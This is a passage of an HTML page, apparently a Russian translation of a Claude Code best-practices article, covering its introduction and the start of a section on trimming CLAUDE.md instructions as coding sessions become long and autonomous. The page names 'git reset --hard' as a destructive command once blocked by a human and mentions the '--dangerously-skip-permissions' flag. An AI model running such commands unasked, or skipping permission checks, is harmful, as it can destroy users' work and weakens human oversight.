@@ -1,0 +1,2769 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
+  <meta name="color-scheme" content="dark" />
+  <meta name="theme-color" content="#0e0e0d" />
+  <meta name="apple-mobile-web-app-capable" content="yes" />
+  <meta name="apple-mobile-web-app-status-bar-style" content="black-translucent" />
+  <meta name="apple-mobile-web-app-title" content="Claude Code" />
+  <title>Переосмысляя лучшие практики Claude Code — claude.dev</title>
+  <meta name="description" content="Наши лучшие практики сместились от промптов к вашей настройке окружения. Как настроить длительные сессии Claude Code так, чтобы они были безопаснее, не сбивались с задачи и проходили ваши проверки." />
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:ital,wght@0,400;0,500;1,400&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&display=swap" rel="stylesheet" />
+
+  <style>
+    :root {
+      /* Anthropic / claude.dev dark palette */
+      --bg: #0e0e0d;
+      --bg-base: #141413;
+      --bg-raised: #181816;
+      --bg-panel: #1e1d1b;
+      --ink: #faf9f5;
+      --ink-2: #b8b6ad;
+      --ink-3: #87867f;
+      --ink-4: #5e5d59;
+      --accent: #d97757;
+      --accent-deep: #c15f3c;
+      --accent-soft: rgba(217, 119, 87, 0.14);
+      --line: rgba(250, 249, 245, 0.16);
+      --line-soft: rgba(250, 249, 245, 0.09);
+      --hover-row: rgba(250, 249, 245, 0.04);
+      --ink-rgb: 250, 249, 245;
+
+      /* Syntax palette (exact claude.dev tokens) */
+      --code-kw: #c792ea;
+      --code-fn: #82aaff;
+      --code-nm: #c3e88d;
+      --code-ar: #89ddff;
+      --code-cm: #87867f;
+      --code-pl: #c2c0b7;
+
+      /* Status colors */
+      --ok: #9ac29a;
+      --bad: #e08a72;
+
+      /* Typography */
+      --sans: "IBM Plex Sans", -apple-system, BlinkMacSystemFont, "SF Pro Text", "Helvetica Neue", sans-serif;
+      --mono: "IBM Plex Mono", ui-monospace, "SF Mono", Menlo, monospace;
+
+      --reader-size: 16.5px;
+      --gutter: 1.5rem;
+      --ease-out: cubic-bezier(0.19, 1, 0.22, 1);
+    }
+
+    *, *::before, *::after {
+      box-sizing: border-box;
+    }
+
+    html {
+      background: var(--bg);
+      color: var(--ink);
+      font-family: var(--sans);
+      font-size: 100%;
+      scroll-behavior: smooth;
+      -webkit-text-size-adjust: 100%;
+      scrollbar-color: var(--ink-4) var(--bg);
+    }
+
+    body {
+      margin: 0;
+      min-height: 100dvh;
+      background:
+        radial-gradient(ellipse 80% 45% at 50% -10%, rgba(217, 119, 87, 0.045), transparent 70%),
+        var(--bg);
+      color: var(--ink);
+      font-family: var(--sans);
+      font-size: var(--reader-size);
+      line-height: 1.72;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+      overflow-x: clip;
+    }
+
+    ::selection {
+      background: rgba(217, 119, 87, 0.32);
+      color: var(--ink);
+    }
+
+    /* Snow background canvas */
+    #snow-canvas {
+      position: fixed;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 0;
+      opacity: 0.9;
+      transition: opacity 0.4s ease;
+    }
+
+    html.snow-off #snow-canvas {
+      opacity: 0;
+    }
+
+    /* Top reading progress line */
+    #top-prog {
+      position: fixed;
+      top: 0;
+      left: 0;
+      height: 2px;
+      width: 0%;
+      background: var(--accent);
+      z-index: 1200;
+      pointer-events: none;
+      transition: width 0.08s linear;
+    }
+
+    /* Minimal sticky top bar (especially convenient on iPhone) */
+    .topbar {
+      position: sticky;
+      top: 0;
+      z-index: 900;
+      padding: calc(env(safe-area-inset-top, 0px) + 10px) var(--gutter) 10px;
+      background: rgba(14, 14, 13, 0.82);
+      backdrop-filter: blur(14px);
+      -webkit-backdrop-filter: blur(14px);
+      border-bottom: 1px solid var(--line-soft);
+    }
+
+    .topbar-in {
+      max-width: 1200px;
+      margin: 0 auto;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      letter-spacing: 0.02em;
+      color: var(--ink);
+      text-decoration: none;
+      min-width: 0;
+    }
+
+    .brand-dot {
+      width: 8px;
+      height: 8px;
+      background: var(--accent);
+      flex: none;
+    }
+
+    .brand-sub {
+      color: var(--ink-3);
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .controls {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      flex: none;
+    }
+
+    .ctrl-btn {
+      appearance: none;
+      background: transparent;
+      border: 1px solid var(--line-soft);
+      color: var(--ink-2);
+      font-family: var(--mono);
+      font-size: 0.75rem;
+      line-height: 1;
+      padding: 7px 9px;
+      cursor: pointer;
+      transition: color 0.15s, border-color 0.15s, background 0.15s;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    .ctrl-btn:hover,
+    .ctrl-btn:focus-visible {
+      color: var(--ink);
+      border-color: var(--line);
+      background: var(--hover-row);
+      outline: none;
+    }
+
+    .ctrl-btn.active {
+      color: var(--accent);
+      border-color: rgba(217, 119, 87, 0.4);
+    }
+
+    .ctrl-pct {
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      color: var(--ink-3);
+      min-width: 3.2ch;
+      text-align: right;
+      margin-right: 4px;
+    }
+
+    /* Main layout wrapper */
+    .wrap {
+      position: relative;
+      z-index: 1;
+      max-width: 1200px;
+      margin: 0 auto;
+      padding: 0 var(--gutter) calc(env(safe-area-inset-bottom, 0px) + 5rem);
+    }
+
+    /* Hero section — claude.dev style */
+    .hero {
+      padding: 3.5rem 0 2.75rem;
+      border-bottom: 1px solid var(--line-soft);
+      display: grid;
+      grid-template-columns: repeat(12, 1fr);
+    }
+
+    .hero-hd {
+      grid-column: 4 / 13;
+      max-width: 720px;
+    }
+
+    .cat-chip {
+      display: inline-block;
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+      color: var(--accent);
+      border: 1px solid rgba(217, 119, 87, 0.35);
+      background: rgba(217, 119, 87, 0.06);
+      padding: 3px 9px;
+      margin-bottom: 1.15rem;
+    }
+
+    .hero h1 {
+      margin: 0;
+      font-family: var(--sans);
+      font-weight: 500;
+      font-size: clamp(1.7rem, 1.2rem + 1.6vw, 2.5rem);
+      line-height: 1.18;
+      letter-spacing: -0.02em;
+      color: var(--ink);
+      text-wrap: balance;
+    }
+
+    .standfirst {
+      margin: 1rem 0 0;
+      font-size: 1.05rem;
+      line-height: 1.6;
+      color: var(--ink-2);
+      max-width: 660px;
+    }
+
+    .meta {
+      margin-top: 2rem;
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: 14px 16px;
+      font-family: var(--mono);
+    }
+
+    .meta .lb {
+      font-size: 0.68rem;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: var(--ink-3);
+      margin-bottom: 5px;
+    }
+
+    .meta .vv {
+      font-family: var(--sans);
+      font-size: 0.875rem;
+      color: var(--ink);
+      padding-left: 1.2em;
+      text-indent: -1.2em;
+    }
+
+    .meta .vv::before {
+      content: "└ ";
+      font-family: var(--mono);
+      color: var(--ink-4);
+    }
+
+    /* Body grid */
+    .body-grid {
+      display: grid;
+      grid-template-columns: repeat(12, 1fr);
+      padding-top: 3.25rem;
+    }
+
+    /* Desktop sticky TOC rail */
+    .rail {
+      grid-column: 1 / 4;
+      align-self: start;
+      position: sticky;
+      top: 4.5rem;
+      max-height: calc(100dvh - 5.5rem);
+      overflow-y: auto;
+      padding-right: 28px;
+      font-family: var(--mono);
+    }
+
+    .rail-th {
+      font-size: 0.7rem;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: var(--ink-3);
+      margin-bottom: 12px;
+    }
+
+    .toc-tree {
+      display: flex;
+      flex-direction: column;
+      gap: 2px;
+    }
+
+    .toc-tree a {
+      display: flex;
+      align-items: baseline;
+      gap: 8px;
+      font-size: 0.75rem;
+      line-height: 1.45;
+      color: var(--ink-3);
+      text-decoration: none;
+      padding: 4px 0;
+      transition: color 0.15s;
+    }
+
+    .toc-tree a .br {
+      color: var(--ink-4);
+      flex: none;
+    }
+
+    .toc-tree a:hover,
+    .toc-tree a.on {
+      color: var(--ink);
+    }
+
+    .toc-tree a.on .br {
+      color: var(--accent);
+    }
+
+    .rail-prog {
+      margin-top: 22px;
+      padding-top: 16px;
+      border-top: 1px solid var(--line-soft);
+      font-size: 0.74rem;
+      color: var(--ink-4);
+    }
+
+    .rail-prog b {
+      color: var(--accent);
+      font-weight: 400;
+    }
+
+    .rail-prog .pct {
+      color: var(--ink-2);
+      margin-left: 8px;
+    }
+
+    .rail-orig {
+      margin-top: 14px;
+      font-size: 0.72rem;
+    }
+
+    .rail-orig a {
+      color: var(--ink-3);
+      text-decoration: none;
+    }
+
+    .rail-orig a:hover {
+      color: var(--ink);
+    }
+
+    /* Main reading prose */
+    .prose {
+      grid-column: 4 / 13;
+      min-width: 0;
+      max-width: 700px;
+    }
+
+    .art-section {
+      margin-bottom: 3.5rem;
+      scroll-margin-top: 4.5rem;
+    }
+
+    .art-section + .art-section {
+      padding-top: 2.25rem;
+      border-top: 1px solid var(--line-soft);
+    }
+
+    .part-kicker {
+      display: inline-block;
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: var(--accent);
+      margin-bottom: 0.65rem;
+    }
+
+    .art-section h2 {
+      margin: 0 0 1.25rem;
+      font-family: var(--mono);
+      font-size: 0.95rem;
+      font-weight: 500;
+      letter-spacing: 0.04em;
+      text-transform: uppercase;
+      line-height: 1.45;
+      color: var(--ink);
+      scroll-margin-top: 4.5rem;
+    }
+
+    .art-section h3 {
+      margin: 2.15rem 0 0.9rem;
+      font-family: var(--mono);
+      font-size: 0.92rem;
+      font-weight: 500;
+      letter-spacing: 0.015em;
+      line-height: 1.45;
+      color: var(--ink);
+      scroll-margin-top: 4.5rem;
+    }
+
+    .art-section p {
+      margin: 0 0 1.05rem;
+      color: var(--ink-2);
+      overflow-wrap: break-word;
+    }
+
+    .art-section strong {
+      color: var(--ink);
+      font-weight: 500;
+    }
+
+    .art-section em {
+      color: #d6d4cb;
+      font-style: italic;
+    }
+
+    .art-section ul,
+    .art-section ol {
+      margin: 0 0 1.15rem;
+      padding-left: 1.35rem;
+      color: var(--ink-2);
+    }
+
+    .art-section li + li {
+      margin-top: 0.5rem;
+    }
+
+    .art-section li::marker {
+      color: var(--ink-3);
+      font-family: var(--mono);
+      font-size: 0.85em;
+    }
+
+    /* Links inside prose */
+    .prose a {
+      color: var(--ink);
+      text-decoration: underline;
+      text-decoration-thickness: 1px;
+      text-underline-offset: 0.22em;
+      text-decoration-color: var(--ink-4);
+      transition: color 0.15s, text-decoration-color 0.15s;
+    }
+
+    .prose a:hover {
+      color: var(--accent);
+      text-decoration-color: var(--accent);
+    }
+
+    /* Inline code */
+    .prose code:not(pre code) {
+      font-family: var(--mono);
+      font-size: 0.84em;
+      color: var(--ink);
+      background: rgba(250, 249, 245, 0.06);
+      border: 1px solid var(--line-soft);
+      padding: 0.08em 0.34em;
+      overflow-wrap: break-word;
+    }
+
+    /* Callout notes (Try it / Keep in mind / Learn more / What to change / Good to know) */
+    .note-box {
+      border-left: 2px solid var(--accent);
+      background: rgba(250, 249, 245, 0.025);
+      padding: 0.85rem 1.05rem;
+      margin: 1.35rem 0;
+    }
+
+    .note-box p:last-child {
+      margin-bottom: 0;
+    }
+
+    .sub-label {
+      margin-top: 1.75rem !important;
+      margin-bottom: 0.75rem !important;
+      font-family: var(--mono);
+      font-size: 0.78rem;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+      color: var(--ink) !important;
+    }
+
+    /* Code & Prompt blocks — exact claude.dev sharp flat framing */
+    .art-code {
+      border: 1px solid var(--line-soft);
+      background: var(--bg-raised);
+      margin: 1.6rem 0;
+    }
+
+    .art-code.art-prompt {
+      border-color: rgba(217, 119, 87, 0.28);
+      background: linear-gradient(180deg, rgba(217, 119, 87, 0.04) 0%, var(--bg-raised) 56px);
+    }
+
+    .art-code .ch {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 8px 14px;
+      border-bottom: 1px solid var(--line-soft);
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+      color: var(--ink);
+    }
+
+    .art-code.art-prompt .ch span:first-child {
+      color: var(--accent);
+    }
+
+    .art-code .ch .lang {
+      color: var(--ink-3);
+      text-transform: none;
+      margin-left: 10px;
+      letter-spacing: 0;
+    }
+
+    .copy-btn {
+      appearance: none;
+      background: transparent;
+      border: none;
+      padding: 2px 4px;
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      letter-spacing: 0.04em;
+      text-transform: uppercase;
+      color: var(--ink-3);
+      cursor: pointer;
+      transition: color 0.15s;
+    }
+
+    .copy-btn:hover {
+      color: var(--ink);
+    }
+
+    .copy-btn.copied {
+      color: var(--ok);
+    }
+
+    .art-code pre {
+      margin: 0;
+      padding: 14px 16px;
+      font-family: var(--mono);
+      font-size: 0.82rem;
+      line-height: 1.6;
+      color: var(--code-pl);
+      overflow-x: auto;
+      -webkit-overflow-scrolling: touch;
+      tab-size: 2;
+    }
+
+    .art-code.art-prompt pre {
+      font-family: var(--sans);
+      font-size: 0.92rem;
+      line-height: 1.65;
+      color: #e4e2d9;
+      white-space: pre-wrap;
+      overflow-wrap: anywhere;
+    }
+
+    .art-code.art-prompt pre code.mono-inline {
+      font-family: var(--mono);
+      font-size: 0.86em;
+      color: var(--ink);
+      background: rgba(250, 249, 245, 0.06);
+      padding: 0.05em 0.28em;
+      border: 1px solid var(--line-soft);
+    }
+
+    .kw { color: var(--code-kw); }
+    .fn { color: var(--code-fn); }
+    .nm { color: var(--code-nm); }
+    .ar { color: var(--code-ar); }
+    .cm { color: var(--code-cm); }
+
+    /* Text-only Schematic Diagrams (replaces video/images cleanly) */
+    .art-schema {
+      border: 1px solid var(--line-soft);
+      background: var(--bg-raised);
+      margin: 1.75rem 0;
+    }
+
+    .art-schema .sh {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 8px 14px;
+      border-bottom: 1px solid var(--line-soft);
+      font-family: var(--mono);
+      font-size: 0.7rem;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+      color: var(--ink-3);
+    }
+
+    .art-schema .sh strong {
+      color: var(--ink);
+      font-weight: 500;
+    }
+
+    .art-schema .sb {
+      padding: 14px 16px;
+      font-family: var(--mono);
+      font-size: 0.79rem;
+      line-height: 1.65;
+      color: var(--ink-2);
+      overflow-x: auto;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    .schema-row {
+      display: flex;
+      align-items: baseline;
+      gap: 10px;
+      padding: 3px 0;
+    }
+
+    .schema-tag {
+      flex: none;
+      font-size: 0.72rem;
+      padding: 1px 6px;
+      border: 1px solid var(--line-soft);
+      color: var(--ink-2);
+      background: rgba(250, 249, 245, 0.03);
+    }
+
+    .schema-tag.ok {
+      border-color: rgba(154, 194, 154, 0.35);
+      color: var(--ok);
+      background: rgba(154, 194, 154, 0.07);
+    }
+
+    .schema-tag.bad {
+      border-color: rgba(217, 119, 87, 0.45);
+      color: var(--accent);
+      background: rgba(217, 119, 87, 0.09);
+    }
+
+    .schema-tag.ask {
+      border-color: rgba(250, 249, 245, 0.25);
+      color: var(--ink);
+    }
+
+    .schema-divider {
+      border-top: 1px dashed var(--line-soft);
+      margin: 10px 0;
+    }
+
+    .art-schema .sc {
+      padding: 10px 14px;
+      border-top: 1px solid var(--line-soft);
+      font-family: var(--sans);
+      font-size: 0.84rem;
+      line-height: 1.5;
+      color: var(--ink-3);
+    }
+
+    /* Tables — exact claude.dev style */
+    .art-table {
+      border: 1px solid var(--line-soft);
+      background: var(--bg-raised);
+      margin: 1.6rem 0;
+      overflow-x: auto;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    .art-table table {
+      width: 100%;
+      border-collapse: collapse;
+      min-width: 440px;
+    }
+
+    .art-table th {
+      text-align: left;
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      letter-spacing: 0.04em;
+      text-transform: uppercase;
+      font-weight: 500;
+      color: var(--ink-3);
+      padding: 11px 14px 9px;
+      border-bottom: 1px solid var(--line-soft);
+      vertical-align: bottom;
+    }
+
+    .art-table td {
+      font-size: 0.9rem;
+      line-height: 1.55;
+      color: var(--ink-2);
+      padding: 10px 14px;
+      border-bottom: 1px solid var(--line-soft);
+      vertical-align: top;
+    }
+
+    .art-table td:last-child {
+      color: var(--ink);
+    }
+
+    .art-table tr:last-child td {
+      border-bottom: none;
+    }
+
+    .art-table tbody tr:hover td {
+      background: var(--hover-row);
+    }
+
+    /* Mobile TOC Drawer (Sheet) */
+    .toc-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      backdrop-filter: blur(4px);
+      -webkit-backdrop-filter: blur(4px);
+      z-index: 1000;
+      opacity: 0;
+      pointer-events: none;
+      transition: opacity 0.25s ease;
+    }
+
+    .toc-backdrop.open {
+      opacity: 1;
+      pointer-events: auto;
+    }
+
+    .toc-drawer {
+      position: fixed;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      max-height: 78dvh;
+      background: #141413;
+      border-top: 1px solid var(--line);
+      z-index: 1050;
+      transform: translateY(100%);
+      transition: transform 0.32s var(--ease-out);
+      display: flex;
+      flex-direction: column;
+      padding-bottom: env(safe-area-inset-bottom, 0px);
+    }
+
+    .toc-drawer.open {
+      transform: translateY(0);
+    }
+
+    .toc-drawer-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 18px;
+      border-bottom: 1px solid var(--line-soft);
+      font-family: var(--mono);
+      font-size: 0.76rem;
+      letter-spacing: 0.06em;
+      text-transform: uppercase;
+      color: var(--ink-3);
+    }
+
+    .toc-drawer-list {
+      overflow-y: auto;
+      padding: 10px 18px 20px;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    .toc-drawer-list a {
+      display: flex;
+      align-items: baseline;
+      gap: 10px;
+      padding: 10px 4px;
+      border-bottom: 1px solid var(--line-soft);
+      font-family: var(--mono);
+      font-size: 0.82rem;
+      line-height: 1.4;
+      color: var(--ink-2);
+      text-decoration: none;
+    }
+
+    .toc-drawer-list a:last-child {
+      border-bottom: none;
+    }
+
+    .toc-drawer-list a.on {
+      color: var(--accent);
+    }
+
+    .toc-drawer-list a .br {
+      color: var(--ink-4);
+      flex: none;
+    }
+
+    /* Footer */
+    .book-footer {
+      margin-top: 4rem;
+      padding-top: 2rem;
+      border-top: 1px solid var(--line-soft);
+      font-family: var(--mono);
+      font-size: 0.76rem;
+      color: var(--ink-3);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      gap: 12px;
+    }
+
+    .book-footer a {
+      color: var(--ink-2);
+      text-decoration: none;
+      border-bottom: 1px solid var(--line-soft);
+    }
+
+    .book-footer a:hover {
+      color: var(--accent);
+      border-bottom-color: var(--accent);
+    }
+
+    /* Resume banner on return */
+    .resume-toast {
+      position: fixed;
+      left: 50%;
+      bottom: calc(env(safe-area-inset-bottom, 0px) + 18px);
+      transform: translateX(-50%) translateY(120%);
+      z-index: 950;
+      background: #1e1d1b;
+      border: 1px solid rgba(217, 119, 87, 0.45);
+      padding: 10px 14px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      font-family: var(--mono);
+      font-size: 0.76rem;
+      color: var(--ink);
+      transition: transform 0.3s var(--ease-out);
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.65);
+      max-width: calc(100vw - 24px);
+    }
+
+    .resume-toast.show {
+      transform: translateX(-50%) translateY(0);
+    }
+
+    .resume-toast button {
+      appearance: none;
+      background: var(--accent);
+      color: #141413;
+      border: none;
+      padding: 5px 10px;
+      font-family: var(--mono);
+      font-size: 0.72rem;
+      font-weight: 500;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+
+    .resume-toast .dismiss {
+      background: transparent;
+      color: var(--ink-3);
+      padding: 4px 6px;
+    }
+
+    /* Responsive mobile / iPhone optimizations */
+    @media (max-width: 900px) {
+      :root {
+        --gutter: 1.15rem;
+      }
+
+      .hero {
+        display: block;
+        padding: 2.25rem 0 2rem;
+      }
+
+      .hero-hd {
+        max-width: none;
+      }
+
+      .meta {
+        grid-template-columns: repeat(2, minmax(0, 1fr));
+        gap: 12px 14px;
+        margin-top: 1.5rem;
+      }
+
+      .body-grid {
+        display: block;
+        padding-top: 2rem;
+      }
+
+      .rail {
+        display: none;
+      }
+
+      .prose {
+        max-width: none;
+      }
+
+      .art-section h2 {
+        font-size: 0.9rem;
+      }
+
+      .art-table table {
+        min-width: 380px;
+      }
+
+      .brand-sub {
+        display: none;
+      }
+    }
+
+    @media (min-width: 901px) {
+      #toc-open-btn {
+        display: none;
+      }
+    }
+  </style>
+</head>
+<body>
+  <canvas id="snow-canvas" aria-hidden="true"></canvas>
+  <div id="top-prog" aria-hidden="true"></div>
+
+  <header class="topbar">
+    <div class="topbar-in">
+      <a class="brand" href="#top">
+        <span class="brand-dot" aria-hidden="true"></span>
+        <span>claude.dev</span>
+        <span class="brand-sub">/ переосмысляя лучшие практики</span>
+      </a>
+      <div class="controls">
+        <span class="ctrl-pct" id="top-pct">0%</span>
+        <button class="ctrl-btn" id="font-dec" type="button" aria-label="Уменьшить шрифт">A−</button>
+        <button class="ctrl-btn" id="font-inc" type="button" aria-label="Увеличить шрифт">A+</button>
+        <button class="ctrl-btn active" id="snow-toggle" type="button" aria-label="Снег" title="Включить/выключить снег">❄</button>
+        <button class="ctrl-btn" id="toc-open-btn" type="button" aria-label="Оглавление">Главы</button>
+      </div>
+    </div>
+  </header>
+
+  <main class="wrap" id="top">
+    <section class="hero">
+      <div class="hero-hd">
+        <span class="cat-chip">Руководства · Playbooks</span>
+        <h1>Переосмысляя лучшие практики Claude Code</h1>
+        <p class="standfirst">
+          Наши лучшие практики сместились от промпта к вашей настройке. Вот как настроить длительные сессии так, чтобы они были безопаснее, не сбивались с задачи и в итоге давали код, который проходит ваши проверки.
+        </p>
+        <div class="meta">
+          <div>
+            <div class="lb">Автор</div>
+            <div class="vv">Лидия Халли</div>
+          </div>
+          <div>
+            <div class="lb">Категория</div>
+            <div class="vv">Playbooks</div>
+          </div>
+          <div>
+            <div class="lb">Опубликовано</div>
+            <div class="vv">16 дек 2026</div>
+          </div>
+          <div>
+            <div class="lb">Чтение</div>
+            <div class="vv">38 минут</div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <div class="body-grid">
+      <aside class="rail" aria-label="Оглавление">
+        <div class="rail-th">Содержание</div>
+        <nav class="toc-tree" id="desktop-toc"></nav>
+        <div class="rail-prog">
+          <span id="rail-bar"><b></b>░░░░░░░░░░</span>
+          <span class="pct" id="rail-pct">0%</span>
+        </div>
+        <div class="rail-orig">
+          <a href="https://claude.dev/blog/rethinking-claude-code-best-practices" target="_blank" rel="noopener">└ Оригинал на claude.dev ↗</a>
+        </div>
+      </aside>
+
+      <article class="prose" id="body">
+
+        <!-- SECTION 0: INTRO -->
+        <section class="art-section" id="intro" data-toc="Вступление">
+          <p>
+            Наши лучшие практики для <a href="https://claude.com/product/claude-code" target="_blank" rel="noopener">Claude Code</a> сильно изменились за этот год. Раньше всё строилось вокруг <a href="https://claude.com/resources/articles/best-practices-for-prompt-engineering" target="_blank" rel="noopener">промпта</a>: вы старались сформулировать запрос правильным образом и дать модели достаточно контекста для работы.
+          </p>
+          <p>
+            Теперь всё гораздо больше касается <a href="https://claude.com/resources/articles/steering-claude-code-skills-hooks-rules-subagents-and-more" target="_blank" rel="noopener">вашей настройки окружения</a>. Модели стали действительно хорошо понимать наши намерения и работать часами подряд, поэтому теперь главное — сделать так, чтобы длительные сессии выполнялись безопасно, а на выходе вы получали качественный код, прошедший ваши собственные проверки.
+          </p>
+          <p>
+            Эта статья предназначена и для вас, <em>и</em> для Claude. Вы можете просто вставить её в свою сессию (в тексте есть готовые примеры промптов, которые можно скопировать напрямую, а <a href="#give-claude-a-bigger-task">в самом конце — один общий промпт</a>, который настроит всё сразу!), но мне очень хочется, чтобы вы тоже уделили время и прочитали её сами. Многое зависит от вашего конкретного проекта и целей, поэтому правда полезно понимать, зачем здесь нужна каждая часть.
+          </p>
+          <p>В начале этого года сессии обычно выглядели примерно так:</p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 01</strong> · Сессия раньше</span><span>ручной цикл</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag">ЗАДАЧА</span><span>«auth.test.ts падает, можешь починить?»</span></div>
+              <div class="schema-row"><span class="schema-tag ok">AUTO</span><span>Read — выполняется сразу</span></div>
+              <div class="schema-row"><span class="schema-tag ask">ЧЕЛОВЕК</span><span>Edit → разрешить · запуск тестов → разрешить · ещё Edit → разрешить</span></div>
+              <div class="schema-row"><span class="schema-tag bad">ОТКАЗ</span><span>git reset --hard → человек вручную запрещает</span></div>
+              <div class="schema-row"><span class="schema-tag ok">ЦЕЛЬ</span><span>Сессия доходит до результата под постоянным присмотром</span></div>
+            </div>
+            <div class="sc">Раньше разработчик сидел прямо в цикле: одобрял правки и тесты по шагам и сам останавливал опасные команды вроде <code>git reset --hard</code>.</div>
+          </div>
+
+          <p>
+            Мы использовали модель вроде Opus 4.5 — отличную для своего времени, но по сравнению с сегодняшним днём она останавливалась намного раньше. Она работала короткими рывками, поэтому приходилось постоянно напоминать ей «продолжай», поправлять её, напоминать о шагах и дописывать в файл <code>CLAUDE.md</code> вещи вроде <code>IMPORTANT</code>.
+          </p>
+          <p>
+            К тому же в начале года ещё не существовало автоматического режима (auto mode), поэтому мы одобряли вручную почти каждый вызов инструмента (например, <code>Edit</code> или <code>Bash</code>). Или, возможно, вы шли более рискованным путём с флагом <code>--dangerously-skip-permissions</code>. Так или иначе, мы как разработчики постоянно находились «внутри цикла» (in the loop): мы обычно знали, что делает Claude, потому что сами писали инструкции и/или одобряли каждый шаг.
+          </p>
+          <p>
+            Но по мере того как модели научились брать на себя более крупные задачи, изменились и наши сессии. Сегодня многие из нас в команде Claude Code запускают множество сессий одновременно — например, через <a href="https://code.claude.com/docs/en/claude-projects" target="_blank" rel="noopener">Projects</a> или <a href="https://claude.com/product/tag" target="_blank" rel="noopener">Claude Tag</a>. Часть из них работает <a href="https://claude.dev/blog/claude-code-in-the-cloud/" target="_blank" rel="noopener">в облаке</a> часами, самостоятельно проверяя свои результаты по ходу дела, а иногда одна сессия даже оркестрирует другие сессии.
+          </p>
+
+          <div class="art-schema">
+            <div class="sh"><span><strong>Схема 02</strong> · Сессии сегодня</span><span>параллельно в облаке</span></div>
+            <div class="sb">
+              <div class="schema-row"><span class="schema-tag">8 СЛОТОВ</span><span>У каждой сессии своя облачная среда</span></div>
+              <div class="schema-row"><span class="schema-tag ok">5 В РАБОТЕ</span><span>Работают автономно и сами проверяют свой код</span></div>
+              <div class="schema-row"><span class="schema-tag ask">ЧЕЛОВЕК</span><span>Запускает новую → ревьюит и мержит готовую → запускает следующую</span></div>
+              <div class="schema-row"><span class="schema-tag ok">ФОН</span><span>Остальные сессии продолжают работать без остановок</span></div>
+            </div>
+            <div class="sc">Вместо надзора за одной локальной сессией разработчик переключается между параллельными облачными задачами: запускает, проверяет результат и вливает готовые PR.</div>
+          </div>
+
+          <p>
+            Естественно, вместе с этим изменились и лучшие практики. Раньше они исходили из того, что мы всегда находимся внутри цикла: направляем сессию, одобряем команды, говорим «нет», проверяем результат и запускаем задачи вручную. На каждом шаге длительных сессий это просто перестало быть возможным. По мере роста возможностей моделей мы передаём Claude всё больше работы, но направлять, одобрять и проверять по-прежнему необходимо.
+          </p>
+          <p>
+            Это значит, что везде, где мы выходим из цикла, эстафету должно подхватить что-то другое. Это либо сама <strong>модель</strong>, либо <strong>обвязка / харнесс</strong> (то есть сам Claude Code), либо <strong>окружение</strong>, в котором он работает (ваш ноутбук, песочница или машина в облаке).
+          </p>
+          <p>
+            Итак, если мы больше не сидим в цикле, чтобы одобрять каждую команду, и запускаем сразу много сессий параллельно, встают два вопроса:
+          </p>
+          <ul>
+            <li>Как убедиться, что код, который он пишет, остаётся качественным?</li>
+            <li>И самое главное: если эти сессии работают часами без нашего присмотра, как убедиться, что они работают безопасно?</li>
+          </ul>
+          <p>
+            Давайте разберём это, взяв ту самую старую сессию и посмотрев, что в ней нужно поменять. Мы пройдёмся по этому в четырёх частях: <strong>направление</strong>, <strong>одобрение</strong>, <strong>проверка</strong> и <strong>оркестрация</strong>.
+          </p>
+        </section>
+
+        <!-- SECTION 1: REMOVE UNNECESSARY INSTRUCTIONS -->
+        <section class="art-section" id="remove-unnecessary-instructions" data-toc="1. Уберите лишние инструкции">
+          <span class="part-kicker">Часть 1 из 4 · Направление</span>
+          <h2>Уберите лишние инструкции</h2>
+
+          <p>
+            Раньше мы постоянно указывали Claude, что и как делать, и многое из этого оседало в нашем <code>CLAUDE.md</code>. Более старым моделям это часто было нужно, но новые модели вроде Opus 5.5 гораздо лучше понимают, что вы имеете в виду.
+          </p>
+          <p>
+            Если вы следовали нашим лучшим практикам начала этого года, у вас в <code>CLAUDE.md</code> всё ещё могут лежать строчки вроде <code>IMPORTANT</code> или <code>NEVER DO THIS</code>. <strong>Если продолжать давить на новые модели так же жёстко, как раньше, это может даже сработать против вас.</strong>
+          </p>
+          <p>
